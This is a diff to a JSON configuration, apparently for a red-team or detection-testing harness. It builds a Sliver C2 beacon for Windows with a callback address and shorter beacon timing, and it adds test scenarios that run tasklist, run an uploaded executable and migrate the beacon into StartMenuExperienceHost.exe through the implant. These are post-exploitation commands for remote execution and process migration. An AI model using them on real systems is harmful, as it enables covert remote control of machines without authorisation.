@@ -14,8 +14,8 @@
     "--http", "${CALLBACK_IP:-192.168.88.13}:8080?force-http=true",
     "--os", "windows",
     "--arch", "amd64",
-    "--seconds", "5",
-    "--jitter", "30",
+    "--seconds", "1",
+    "--jitter", "1",
     "--out", "dist/beacon.exe"
   ],
   "exe_path": "dist/beacon.exe",
@@ -44,6 +44,43 @@
     ".git", "dist", ".gocache", ".gomodcache", "__pycache__",
     "*.pyc", "*.log"
   ],
+
+  "c2_scenarios": {
+    "enabled": true,
+    "runtime_s": 120,
+    "timeout_s": "${DETONATE_TIMEOUT_S:-900}",
+    "callback_timeout_s": "${DETONATE_TIMEOUT_S:-900}",
+    "scenarios": [
+      {
+        "name": "local_program_execution",
+        "description": "Execute tasklist.exe through the Sliver beacon using shell and execute",
+        "commands": [
+          "shell tasklist.exe",
+          "execute tasklist.exe"
+        ],
+        "expect_contains": ["Image Name", "tasklist.exe"],
+        "timeout_s": 90
+      },
+      {
+        "name": "remote_program_execution",
+        "description": "Upload the mingw hello-world PE and execute it through the Sliver beacon using run",
+        "commands": [
+          "run /home/dobin/repos/Mutagen-ICE/data/exe/hello.exe"
+        ],
+        "expect_contains": ["hello world from mingw"],
+        "timeout_s": 120
+      },
+      {
+        "name": "migrate",
+        "description": "Migrate the Sliver beacon into StartMenuExperienceHost.exe",
+        "commands": [
+          "migrate StartMenuExperienceHost.exe"
+        ],
+        "expect_contains": ["Successfully migrated to"],
+        "timeout_s": 120
+      }
+    ]
+  },
 
   "threat_intel": true,
   "threat_intel_url": "https://defendersearch.r00ted.ch/api/threat"
